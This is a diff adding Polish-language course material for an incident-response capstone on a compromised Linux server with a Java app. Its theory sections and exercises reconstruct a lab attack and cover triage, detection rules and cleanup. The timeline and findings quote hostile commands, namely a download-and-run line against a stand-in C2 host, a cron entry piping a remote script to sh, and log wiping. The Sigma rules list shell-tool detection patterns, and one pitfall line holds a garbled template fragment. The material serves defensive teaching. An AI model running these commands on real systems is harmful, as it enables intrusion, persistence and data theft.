@@ -1,5 +1,1430 @@
 {
-  "theory": [],
-  "exercises": [],
-  "quiz": []
+  "theory": [
+    {
+      "type": "INTRO",
+      "heading": "Boss: przejęty serwer Linux z aplikacją Java",
+      "body": "Zadanie zamykające rozdział. Serwer srv-app01 z usługą zamówień w Javie został przejęty — Twoja rola: analityk i lider reagowania. Masz to, co zbudowały poprzednie lekcje: centralny kolektor logów aplikacji (19/02), sondę sieciową przy ruchu wychodzącym, bazę FIM sprzed incydentu (19/06), wiedzę o trwałości (19/05), procesach i eBPF (19/04), audycie (19/03), uprawnieniach (19/01) i MAC (19/07). Musisz ustalić wektor wejścia, działania napastnika, trwałość i wyciek; zabezpieczyć dowody zgodnie z kolejnością ulotności; oczyścić host i napisać 3 detekcje, które zadziałają na atak, a nie na ruch legalny. Lab odgrywa atak naprawdę (w izolowanym kontenerze), a potem prowadzi dochodzenie od zera na podstawie zebranych dowodów.",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "Przebieg incydentu i role dowodów",
+      "body": "Atak w labie: rekonesans z 127.0.0.66 (6 żądań → 404: /actuator, /.env, /admin, /swagger-ui.html), RCE przez zapomniany endpoint /debug?cmd= (aplikacja jako root — błąd z 19/01), pobranie etapu 2 z C2 (127.0.0.77:8000) do /dev/shm, trwałość (cron z curl|sh i podrobionym mtime, klucz SSH roota), tylne drzwi (kopia python3 w /var/tmp/.kw uruchomiona z argv[0] „[kworker/u8:2-events]” na porcie 31337), zebranie danych (tar: application.properties z hasłem bazy, /etc/shadow, /root/.ssh) i wysłanie POST-em do C2, wyczyszczenie lokalnego access.log z wpisów atakującego. Źródła dowodów: kolektor centralny (65 wpisów), lokalny log (57 — brakuje 8), procesy i gniazda (/proc, ss), pliki z metadanymi, FIM, pcap z sondy NSM.",
+      "code": null
+    },
+    {
+      "type": "ANALOGY",
+      "heading": "Włamanie do sklepu z kamerami w chmurze",
+      "body": "Złodziej wszedł tylnymi drzwiami, które ktoś zostawił otwarte „do testów” (/debug). Najpierw szarpał za klamki (404), potem wszedł, dorobił klucz i ukrył go pod wycieraczką (klucz SSH), ustawił automat, który co kwadrans wpuszcza wspólnika (cron), przebrał pomocnika w mundur ochrony (proces udający wątek jądra), wyniósł sejf z kluczami (shadow, hasło bazy) i wymazał nagranie z lokalnego rejestratora. Ale kamery wysyłały obraz na bieżąco do chmury (kolektor), a licznik przy bramie zważył, ile wyniesiono (pcap). Śledczy najpierw spisuje, kto jest w sklepie (procesy) i co otwarte (połączenia), dopiero potem przegląda szafy (pliki) i nagrania.",
+      "code": null
+    },
+    {
+      "type": "VISUAL_EXAMPLE",
+      "heading": "Lab: oś czasu z dowodów",
+      "body": "Zrekonstruowana z kolektora (żądania) i ctime plików (zmiany na dysku):\n10:38:36  web  127.0.0.66 GET /actuator/health → 404\n10:38:36  web  127.0.0.66 GET /actuator/env → 404\n10:38:36  web  127.0.0.66 GET /.env → 404\n10:38:36  web  127.0.0.66 GET /admin → 404\n10:38:36  web  127.0.0.66 GET /api/v1/users → 404\n10:38:36  web  127.0.0.66 GET /swagger-ui.html → 404\n10:38:37  web  127.0.0.66 GET /debug?cmd=id → 200\n10:38:37  web  127.0.0.66 GET /debug?cmd=uname -a; cat /etc/passwd | head -3 → 200\n10:38:38  web  127.0.0.66 GET /debug?cmd=curl -s http://127.0.0.77:8000/s.sh -o /dev/shm/.s; bash /dev/shm/.s → 200\n10:38:38  plik /dev/shm/.s\n10:38:38  plik /etc/cron.d/php-sessionclean [timestomp mtime=2025-06-02]\n10:38:38  plik /root/.ssh/authorized_keys\n10:38:38  plik /var/tmp/.kw\n\nPolecenia wykonane przez RCE (z parametru cmd w logu centralnym):\n1) id\n2) uname -a; cat /etc/passwd | head -3\n3) curl -s http://127.0.0.77:8000/s.sh -o /dev/shm/.s; bash /dev/shm/.s\n\nCron ma mtime 2025-06-02 (podrobiony), ale ctime z chwili ataku — timestomping wykryty dzięki porównaniu z bazą FIM.",
+      "code": null,
+      "image": "netsec/ns19-08-1.svg",
+      "imageAlt": "Łańcuch ataku na srv-app01. Wejście: rekonesans: 6×404: /debug?cmd= → 200: aplikacja jako root. Zagnieżdżenie: etap 2 z C2 → /dev/shm: cron curl|sh (timestomp): klucz SSH, [kworker] :31337. Cel i ślady: wyciek 508 B do C2: shadow, hasło bazy, klucze: lokalny log wyczyszczony. Każdy etap zostawił dowód poza zasięgiem napastnika."
+    },
+    {
+      "type": "CODE_BASIC",
+      "heading": "Triage: kolejność ulotności i łańcuch dowodowy",
+      "body": "triage.sh zbiera dowody wg RFC 3227: najpierw to, co znika (procesy, połączenia), potem pliki i logi; każdy plik dostaje SHA-256 w manifeście, a działania — wpis w chain_of_custody.txt.",
+      "code": "bash triage.sh /evidence/srv-app01-<czas> /root/fim_base.sha256\n\n# 1) ulotne:  ps -eo pid,ppid,user,lstart,args; /proc/PID/{exe,comm,cmdline}; ss -tanp; ss -tlnp\n# 2) pliki:   cron, authorized_keys, passwd, sudoers.d, konfiguracja aplikacji (cp -p + stat mtime/ctime)\n#             /tmp, /dev/shm, /var/tmp — hashe\n# 3) logi:    access.log lokalny + kopia z kolektora + pcap NSM\n# 4) FIM:     sha256sum -c baza; pliki dodane względem bazy\n# 5) manifest.sha256 (19 plików) + archiwum\n\npaczka: srv-app01-20261205T103845Z.tgz\nSHA-256: 5bde798f14e444c29d31a84d13f02788a3a6a7f049fe6d84c4f4602d1779a2d2\n\nchain_of_custody.txt:\nstart triage host=srv-app01 analityk=lab19 narzędzia=bash,procps,iproute2,coreutils\nulotne zebrane\npliki zebrane\nlogi zebrane (lokalne + kolektor + pcap NSM)\nFIM porównany\nmanifest: 19 plików",
+      "image": "netsec/ns19-08-2.svg",
+      "imageAlt": "Triage wg ulotności. 1. Ulotne: procesy + /proc/PID/exe: ss: połączenia, nasłuch: kopia exe podejrzanych. 2. Pliki i logi: cron, klucze, /tmp, /var/tmp: log lokalny + kolektor: pcap z sondy NSM. 3. Integralność: FIM vs baza: manifest SHA-256: łańcuch dowodowy. Najpierw to, co znika — potem to, co zostaje."
+    },
+    {
+      "type": "CODE_PRACTICAL",
+      "heading": "Lab: ustalenia analizy",
+      "body": "analyze.py łączy źródła: kolektor vs lokalny log (zacieranie), procesy (exe vs argv[0]), gniazda, pliki, FIM, pcap.",
+      "code": "wektor wejścia: 127.0.0.66 GET /debug?cmd=id → 200\nrekonesans: 6 żądań → 404\nzacieranie: kolektor 65 wpisów, lokalnie 57 — brak 8 z 9 żądań atakującego\n            (ostatnie — uruchamiające etap 2 — zapisało się PO czyszczeniu)\ntylne drzwi: pid 4448 argv[0]='[kworker/u8:2-events]' comm='.kw' exe=/var/tmp/.kw\n             LISTEN 0 5 0.0.0.0:31337 0.0.0.0:* users:((\".kw\",pid=4448,fd=3))\ntrwałość:    /etc/cron.d/php-sessionclean: */15 * * * * root curl -s http://127.0.0.77:8000/s.sh | sh >/dev/null 2>&1\n             /root/.ssh/authorized_keys: root@kali\nFIM dodane:  /etc/cron.d/php-sessionclean, /root/.ssh/authorized_keys\npliki tymczasowe: /dev/shm/.s, /var/tmp/.kw\nwyciek (pcap): 747 B w 2 pakietach do 127.0.0.77:8000 (pierwszy: 'GET /s.sh HTTP/1.1')\n             C2 potwierdza POST /upload 508 B (tar: application.properties, shadow, .ssh)",
+      "image": "netsec/ns19-08-3.svg",
+      "imageAlt": "Trzy detekcje z testami. D1 web RCE: /debug lub cmd w parametrach: 3 trafienia ataku: 0 na ruchu legalnym. D2 maskowanie: argv[0] „[…]” + exe użytkownika: exe /var/tmp/.kw: po oczyszczeniu: 0. D3 cron: (curl|wget) … | sh: php-sessionclean: po oczyszczeniu: 0. Detekcja bez testu ujemnego to generator szumu."
+    },
+    {
+      "type": "STEP_BY_STEP",
+      "heading": "Reagowanie krok po kroku (NIST SP 800-61)",
+      "body": "1. Przygotowanie (przed incydentem): kolektor logów poza hostem, baza FIM, sonda NSM, procedura triage — bez tego nie ma czego analizować.\n2. Wykrycie i analiza: alert (np. D1 — RCE w logu aplikacji), potwierdzenie, triage wg ulotności, oś czasu, zakres (konta, sekrety, inne hosty — czy klucz root@kali logował się gdzie indziej?).\n3. Ograniczenie: krótko — izolacja sieciowa hosta lub blokada C2 i atakującego; dowody PRZED zabiciem procesów.\n4. Usunięcie: tylne drzwi (kill po ścieżce exe, nie po nazwie), trwałość (cron, klucz), pliki w /dev/shm i /var/tmp, przyczyna (wersja bez /debug, aplikacja nie jako root).\n5. Odtworzenie: rotacja wszystkich sekretów z wycieku (hasło bazy, hasła z shadow — kont ludzkich, klucze SSH), monitorowanie wzmożone, ponowny triage = czysto.\n6. Wnioski: dlaczego /debug trafił do produkcji, dlaczego root, czemu wykrycie dopiero teraz; nowe detekcje (D1–D3) i ich testy.\nW labie po oczyszczeniu: D2 = 0, D3 = 0, /debug → 404, /api/orders → 200, FIM: zmieniony tylko /opt/app/application.properties (nowe hasło).",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "Trzy detekcje z labu",
+      "body": "D1 web_rce (log aplikacji/WAF): odpowiedź 200 na żądanie do endpointu diagnostycznego albo z poleceniem powłoki w parametrach (cmd=, ;, |, /bin/sh, curl, wget, /dev/shm). Lab: 3 trafienia, wszystkie z 127.0.0.66; na ruchu 6 legalnych źródeł: 0. D2 masquerade (host/EDR/osquery): proces, którego argv[0] wygląda jak wątek jądra („[…]”) lub którego plik leży w /dev/shm, /tmp, /var/tmp, ale ma plik wykonywalny w przestrzeni użytkownika (prawdziwe wątki jądra nie mają /proc/PID/exe). Lab: pid 4448. D3 cron_download (FIM/auditd/osquery): wpis harmonogramu pobierający i wykonujący kod (curl|wget … | sh). Lab: /etc/cron.d/php-sessionclean. Każda detekcja ma test dodatni (atak) i ujemny (ruch legalny, czysty host po oczyszczeniu).",
+      "code": null,
+      "image": "netsec/ns19-08-4.svg",
+      "imageAlt": "Oczyszczenie i weryfikacja. Usunięcie: kill po exe: cron, klucz, pliki: wersja bez /debug. Odtworzenie: rotacja hasła bazy: hasła kont, klucze SSH: sprawdzenie innych hostów. Weryfikacja: ponowny triage: D2 = 0, D3 = 0: /debug → 404. Bez rotacji sekretów napastnik wraca drzwiami frontowymi."
+    },
+    {
+      "type": "USAGE",
+      "heading": "Detekcje jako reguły Sigma",
+      "body": "Ta sama logika zapisana jako przenośne reguły (do SIEM lub hayabusa/chainsaw jak w 18/09).",
+      "code": "title: RCE przez parametr polecenia w aplikacji WWW (D1)\nlogsource: {category: webserver}\ndetection:\n  sel_path: {cs-uri-stem: ['/debug', '/actuator/exec', '/console']}\n  sel_cmd: {cs-uri-query|contains: ['cmd=', '%3B', '%7C', '/bin/sh', 'curl', 'wget', '/dev/shm']}\n  ok: {sc-status: 200}\n  condition: (sel_path or sel_cmd) and ok\nlevel: critical\n---\ntitle: Proces podszywający się pod wątek jądra (D2)\nlogsource: {product: linux, category: process_creation}\ndetection:\n  sel: {CommandLine|startswith: '['}\n  user_exe: {Image|startswith: ['/', '/dev/shm/', '/tmp/', '/var/tmp/']}\n  condition: sel and user_exe\nlevel: high\n---\ntitle: Cron pobiera i wykonuje skrypt (D3)\nlogsource: {product: linux, category: file_event}\ndetection:\n  sel: {TargetFilename|startswith: ['/etc/cron', '/var/spool/cron']}\n  # treść pliku sprawdzana przez FIM/osquery: (curl|wget) ... | sh\n  condition: sel\nlevel: high"
+    },
+    {
+      "type": "PITFALL",
+      "heading": "Pułapki reagowania na przejęty serwer Linux",
+      "body": "Zabicie procesu przed zebraniem dowodów — tracisz /proc/PID (exe, cmdline, mapy, połączenia). Szukanie po nazwie procesu — „kworker” wygląda niewinnie; w labie argv[0] „[kworker/u8:2-events]”, a comm „.kw” i exe /var/tmp/.kw zdradzają podróbkę. Ufanie lokalnym logom — brakowało 8 wpisów; prawdę miał kolektor. Ufanie mtime — cron „z \"+stompMt+\"”. Pominięcie sekretów z wycieku — usunięcie trwałości bez rotacji hasła bazy i kluczy = atakujący wraca drzwiami frontowymi. Restart aplikacji tą samą wersją — /debug dalej otwarty. Założenie, że /dev/shm z noexec chroni — w labie Docker ma noexec na /dev/shm (pierwsza wersja tylnych drzwi tam nie wystartowała), ale skrypt uruchomiony przez „bash /dev/shm/.s” zadziałał, bo czyta go interpreter. Brak sprawdzenia innych hostów — klucz SSH i hasła z shadow mogą działać gdzie indziej.",
+      "code": null
+    },
+    {
+      "type": "NOTE",
+      "heading": "Lekcje dla zespołu aplikacji Java",
+      "body": "Wektor to klasyczny błąd aplikacyjny: endpoint diagnostyczny wykonujący polecenia trafił do produkcji, a aplikacja działała jako root. Obrona warstwowa z rozdziału przerwałaby łańcuch w wielu miejscach: przegląd kodu i testy bezpieczeństwa (żadnego Runtime.exec z parametrami żądania; Spring Boot Actuator bez endpointów wykonujących), konto systemowe zamiast roota (19/01 — atakujący nie zapisałby /etc/cron.d ani nie przeczytał shadow), MAC/Landlock blokujący powłokę (19/07 — RCE kończy się na error=13), Falco/eBPF alarmujący na proces potomny JVM (19/04), auditd/FIM na miejscach trwałości (19/03, 19/06), egress filtering (C2 niedostępne), logi aplikacji do kolektora (19/02 — zacieranie bezskuteczne). W kontenerze: obraz bez powłoki, readOnlyRootFilesystem, brak tokenu konta usługi. Każda z tych warstw jest tania w porównaniu z kosztem incydentu.",
+      "code": null
+    },
+    {
+      "type": "CODE_WRONG",
+      "heading": "Reakcje, które pogarszają sytuację",
+      "body": "Typowe błędy pierwszej godziny incydentu.",
+      "code": "# 1) „sprzątanie” przed dowodami — /proc/PID znika\npkill -f kworker            # po nazwie: może trafić inne procesy, a dowody z /proc/PID znikają\nreboot                      # pamięć, połączenia, procesy — stracone\n\n# 2) analiza tylko lokalnego logu (wyczyszczony)\ngrep 127.0.0.66 /var/log/app/access.log   # lab: 1 wpis zamiast 9\n\n# 3) usunięcie crona bez reszty i bez rotacji sekretów\nrm /etc/cron.d/php-sessionclean   # klucz SSH, tylne drzwi, hasło bazy z wycieku — zostają\n\n# 4) restart tą samą wersją — /debug nadal działa"
+    },
+    {
+      "type": "CODE_RIGHT",
+      "heading": "Ograniczenie, oczyszczenie i weryfikacja z labu",
+      "body": "Po triage: zabicie po ścieżce pliku wykonywalnego, usunięcie trwałości, rotacja sekretu, poprawiona wersja, ponowny triage.",
+      "code": "for p in /proc/[0-9]*; do [ \"$(readlink $p/exe)\" = /var/tmp/.kw ] && kill -9 ${p#/proc/}; done\nrm -f /etc/cron.d/php-sessionclean /var/tmp/.kw /dev/shm/.s\nsed -i '/root@kali/d' /root/.ssh/authorized_keys\n# rotacja: hasło bazy (application.properties + baza), hasła kont z shadow, klucze SSH\njava -Dfixed=true -jar app.jar       # wersja bez /debug (docelowo: nie jako root)\n\n# weryfikacja (ponowny triage + analiza):\nD2 masquerade: 0  D3 cron: 0\n/debug → 404, /api/orders → 200\nFIM względem bazy: zmieniony /opt/app/application.properties, dodane: brak\n# D1 nadal liczy 3 historyczne trafienia w kolektorze — to dowód, nie nowy atak"
+    },
+    {
+      "type": "SUMMARY",
+      "heading": "Najważniejsze fakty",
+      "body": "Łańcuch: rekonesans (6×404) → RCE /debug (aplikacja jako root) → etap 2 z C2 → cron z curl|sh (timestomp) + klucz SSH → tylne drzwi „[kworker…]” z /var/tmp na 31337 → wyciek 508 B (hasło bazy, shadow, klucze) → czyszczenie lokalnego logu. Dowody: kolektor (65 wpisów; lokalnie brak 8), /proc (exe vs argv[0]), ss, FIM, pcap (747 B do C2), manifest SHA-256 (19 plików) i łańcuch dowodowy. Detekcje: D1 web RCE (3 trafienia, 0 na ruchu legalnym), D2 maskowanie procesu, D3 cron pobierający kod — wszystkie z testem dodatnim i ujemnym. Reakcja wg NIST 800-61: dowody przed sprzątaniem, usunięcie wszystkich elementów, rotacja sekretów, poprawka przyczyny, ponowny triage. Egzaminy: CySA+ (IR, analiza hosta i logów), Security+ (IR, dowody), BTL1 (DFIR).",
+      "code": null
+    }
+  ],
+  "exercises": [
+    {
+      "prompt": "Sześć 404 z jednego IP w sekundę — przygotuj analizę i test poprawki.\n/actuator/health, /actuator/env, /.env, /admin, /api/v1/users, /swagger-ui.html z 127.0.0.66.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: rekonesans.",
+      "solution": "Wniosek: Rekonesans aplikacji.\nSprawdzenie: Inne żądania z IP, czas, User-Agent.\nOdbiór: Alert na serie 404 do znanych ścieżek, WAF.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "200 dla /debug?cmd=id — przygotuj analizę i test poprawki.\nKolektor: 127.0.0.66 GET /debug?cmd=id → 200.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: wejście.",
+      "solution": "Wniosek: RCE przez endpoint diagnostyczny.\nSprawdzenie: Kolejne żądania, procesy potomne JVM.\nOdbiór: Wyłączenie endpointu, reguła D1.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Lokalny access.log bez wpisów atakującego — przygotuj analizę i test poprawki.\nKolektor 65, lokalnie 57 — brak 8.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: zacieranie.",
+      "solution": "Wniosek: Zacieranie śladów.\nSprawdzenie: Porównanie z kolektorem, ctime logu.\nOdbiór: Centralne logowanie, alert na rozbieżność.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Proces [kworker/u8:2-events] z plikiem w /var/tmp — przygotuj analizę i test poprawki.\n/proc/4448/exe → /var/tmp/.kw.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: maskowanie.",
+      "solution": "Wniosek: Tylne drzwi maskujące się nazwą.\nSprawdzenie: exe, comm, cmdline, gniazda.\nOdbiór: Zabicie po exe (po dowodach), reguła D2.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Nasłuch na 31337 — przygotuj analizę i test poprawki.\nss -tlnp: \".kw\" na 0.0.0.0:31337.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: port.",
+      "solution": "Wniosek: Tylne drzwi sieciowe.\nSprawdzenie: Połączenia przychodzące, zapora.\nOdbiór: Zamknięcie, filtrowanie ruchu przychodzącego.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Cron php-sessionclean z curl | sh — przygotuj analizę i test poprawki.\nPlik spoza bazy FIM, mtime 2025, ctime dziś.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: trwałość.",
+      "solution": "Wniosek: Trwałość przez cron z timestompingiem.\nSprawdzenie: Treść, ctime, FIM.\nOdbiór: Usunięcie, reguła D3.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Nowy klucz root@kali — przygotuj analizę i test poprawki.\nauthorized_keys roota dodany w trakcie ataku.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: klucz.",
+      "solution": "Wniosek: Trwałość przez klucz SSH.\nSprawdzenie: Logowania tym kluczem na innych hostach.\nOdbiór: Usunięcie, PermitRootLogin no.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "POST do 127.0.0.77:8000/upload — przygotuj analizę i test poprawki.\npcap: 747 B do C2.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: wyciek.",
+      "solution": "Wniosek: Wyciek danych.\nSprawdzenie: Zawartość (tar), czas, rozmiar.\nOdbiór: Rotacja wszystkich sekretów z paczki.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Ostatnie żądanie ataku zostało w lokalnym logu — przygotuj analizę i test poprawki.\nBrakuje 8 z 9 wpisów.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: kolejność.",
+      "solution": "Wniosek: Żądanie zapisane po czyszczeniu (logowanie po zakończeniu obsługi).\nSprawdzenie: Kolejność zapisu w aplikacji.\nOdbiór: Ślad niekompletnego zacierania — ważny dowód.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Tylne drzwi nie startują z /dev/shm — przygotuj analizę i test poprawki.\nPierwsza wersja ataku: brak procesu.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: noexec.",
+      "solution": "Wniosek: /dev/shm zamontowany z noexec.\nSprawdzenie: mount | grep shm.\nOdbiór: noexec także na /tmp, /var/tmp — ale skrypty przez interpreter dalej działają.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Analityk zabił proces przed triage — przygotuj analizę i test poprawki.\nBrak /proc/PID — nie wiadomo, co to było.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Pułapki.",
+      "solution": "Wniosek: Złamana kolejność ulotności.\nSprawdzenie: Co zostało (pliki, logi).\nOdbiór: Procedura: dowody przed ograniczeniem.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Reguła D1 trafia legalny ruch — przygotuj analizę i test poprawki.\nAlert dla /api/orders?sort=a;b.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Detekcje.",
+      "solution": "Wniosek: Zbyt szeroki wzorzec.\nSprawdzenie: Test ujemny na ruchu legalnym.\nOdbiór: Zawężenie (status, endpoint, kontekst).\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Po oczyszczeniu D1 nadal liczy trafienia — przygotuj analizę i test poprawki.\nKolektor zawiera historyczne wpisy ataku.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: po.",
+      "solution": "Wniosek: Dane historyczne, nie nowy atak.\nSprawdzenie: Czas trafień.\nOdbiór: Okno czasowe reguły, oznaczenie incydentu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Hasło bazy z wycieku nadal działa — przygotuj analizę i test poprawki.\nPo sprzątaniu brak rotacji.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Odtworzenie.",
+      "solution": "Wniosek: Niepełne odtworzenie.\nSprawdzenie: Lista sekretów w paczce.\nOdbiór: Rotacja hasła bazy, kluczy, haseł kont.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Aplikacja po restarcie ma nadal /debug — przygotuj analizę i test poprawki.\nRestart tą samą wersją.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: fixed.",
+      "solution": "Wniosek: Nienaprawiona przyczyna.\nSprawdzenie: Wersja, konfiguracja.\nOdbiór: Wydanie bez /debug, test bezpieczeństwa.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Aplikacja działała jako root — przygotuj analizę i test poprawki.\nAtakujący pisał do /etc/cron.d i czytał shadow.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Przyczyna.",
+      "solution": "Wniosek: Błąd konfiguracji (19/01).\nSprawdzenie: Użytkownik procesu.\nOdbiór: Konto systemowe, AmbientCapabilities.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Brak alertu z Falco na spawn z JVM — przygotuj analizę i test poprawki.\nNa hoście nie było sensora.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Luka.",
+      "solution": "Wniosek: Brak warstwy runtime (19/04).\nSprawdzenie: Pokrycie sensorami.\nOdbiór: Wdrożenie reguły „JVM spawned process”.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Brak egress filtering — przygotuj analizę i test poprawki.\nSerwer swobodnie łączył się z C2.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Luka.",
+      "solution": "Wniosek: Brak ograniczenia ruchu wychodzącego.\nSprawdzenie: Reguły zapory.\nOdbiór: Lista dozwolonych celów, proxy.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Manifest SHA-256 dowodów — przygotuj analizę i test poprawki.\nPaczka srv-app01-20261205T103845Z.tgz.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Dowody.",
+      "solution": "Wniosek: Integralność dowodów.\nSprawdzenie: sha256sum -c manifest.\nOdbiór: Przechowywanie poza hostem, łańcuch dowodowy.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Klucz atakującego na innych serwerach — przygotuj analizę i test poprawki.\nroot@kali w authorized_keys gdzie indziej.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Zakres.",
+      "solution": "Wniosek: Ruch boczny / szerszy zakres.\nSprawdzenie: osquery authorized_keys na flocie.\nOdbiór: Usunięcie wszędzie, przegląd logowań.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Oś czasu z labu:\n10:38:36  web  127.0.0.66 GET /actuator/health → 404\n10:38:36  web  127.0.0.66 GET /actuator/env → 404\n10:38:36  web  127.0.0.66 GET /.env → 404\n10:38:36  web  127.0.0.66 GET /admin → 404\n10:38:36  web  127.0.0.66 GET /api/v1/users → 404\n10:38:36  web  127.0.0.66 GET /swagger-ui.html → 404\n10:38:37  web  127.0.0.66 GET /debug?cmd=id → 200\n10:38:37  web  127.0.0.66 GET /debug?cmd=uname -a; cat /etc/passwd | head -3 → 200\n10:38:38  web  127.0.0.66 GET /debug?cmd=curl -s http://127.0.0.77:8000/s.sh -o /dev/shm/.s; bash /dev/shm/.s → 200\n10:38:38  plik /dev/shm/.s\n10:38:38  plik /etc/cron.d/php-sessionclean [timestomp mtime=2025-06-02]\n10:38:38  plik /root/.ssh/authorized_keys\n10:38:38  plik /var/tmp/.kw\nZmapuj etapy na MITRE ATT&CK i wskaż dowód każdego.",
+      "hint": "T1595, T1190, T1105, T1053.003, T1098.004, T1036, T1041, T1070.",
+      "solution": "Rekonesans aplikacji (T1595.003 — skan ścieżek): 6×404 z 127.0.0.66 (kolektor). Wejście (T1190 — exploit aplikacji publicznej): /debug?cmd=id → 200. Wykonanie (T1059.004 — powłoka Unix): polecenia w cmd. Pobranie narzędzi (T1105): curl z C2 do /dev/shm/.s (log + ctime pliku). Trwałość: cron (T1053.003) z timestompingiem (T1070.006), klucz SSH (T1098.004). Maskowanie (T1036.004/.005 — podrobiona nazwa procesu): argv[0] „[kworker…]”, exe /var/tmp/.kw. Wyciek przez kanał C2 (T1041): pcap 747 B. Zacieranie (T1070.002 — czyszczenie logów): brak 8 wpisów lokalnie."
+    },
+    {
+      "prompt": "Lokalny log ma 57 wpisów, kolektor 65. Brakuje 8 z 9 żądań atakującego. Wyjaśnij, co się stało i dlaczego jedno żądanie przetrwało.",
+      "hint": "sed -i po stronie atakującego, moment zapisu logu.",
+      "solution": "Etap 2 wykonał sed -i '/127.0.0.66/d' na lokalnym access.log — usunął wszystkie dotychczasowe wpisy atakującego. Żądanie, które uruchomiło etap 2 (/debug?cmd=curl…; bash /dev/shm/.s), było jeszcze w obsłudze — aplikacja zapisuje wpis PO zakończeniu polecenia, więc trafił do pliku już po czyszczeniu. Kolektor dostawał kopię każdego wpisu na bieżąco (UDP z aplikacji), więc ma komplet. Wnioski: centralne logowanie jest źródłem prawdy, a rozbieżność lokalny vs centralny to sama w sobie detekcja zacierania."
+    },
+    {
+      "prompt": "Proces: pid 4448, argv[0] „[kworker/u8:2-events]”, comm „.kw”, exe /var/tmp/.kw. Udowodnij, że to podróbka, i opisz bezpieczne postępowanie.",
+      "hint": "Wątki jądra nie mają exe; comm vs argv[0].",
+      "solution": "Prawdziwe wątki jądra (kworker, ksoftirqd) nie mają pliku wykonywalnego — readlink /proc/PID/exe jest pusty, a cmdline puste (ps pokazuje nazwę w nawiasach z comm). Tu exe = /var/tmp/.kw (kopia python3), comm = „.kw” (nazwa pliku), a nawiasy pochodzą z podrobionego argv[0] (exec -a). Dodatkowo nasłuch na 31337 i rodzic spoza kthreadd. Postępowanie: zabezpiecz /proc/4448 (cmdline, environ, maps, fd, exe — kopia pliku: cp /proc/PID/exe), połączenia (ss -p), dopiero potem kill -9 po ścieżce exe, usunięcie pliku, reguła D2 na przyszłość."
+    },
+    {
+      "prompt": "Napisz i przetestuj (opisowo) 3 detekcje z labu: dodatni i ujemny przypadek dla każdej.",
+      "hint": "D1 web, D2 proces, D3 cron.",
+      "solution": "D1 web_rce: 200 dla /debug lub parametru z poleceniem powłoki — dodatni: 3 żądania /debug?cmd= (lab: 3), ujemny: 6 legalne źródła, /api/orders i / (lab: 0 trafień). D2 masquerade: argv[0] „[…]” lub exe w /dev/shm,/tmp,/var/tmp przy niepustym exe — dodatni: pid 4448, ujemny: czysty host po oczyszczeniu (lab: 0). D3 cron_download: wpis cron z (curl|wget)…|sh — dodatni: /etc/cron.d/php-sessionclean, ujemny: e2scrub_all i inne pliki pakietów oraz host po oczyszczeniu (lab: 0). Testy uruchamiać automatycznie (jak lab) przy każdej zmianie reguł."
+    },
+    {
+      "prompt": "Paczka dowodów: srv-app01-20261205T103845Z.tgz (SHA-256 5bde798f14e444c2…), manifest 19 plików. Opisz, jak zachować jej wartość dowodową od zebrania do raportu.",
+      "hint": "Hash, łańcuch dowodowy, kopia robocza, przechowywanie.",
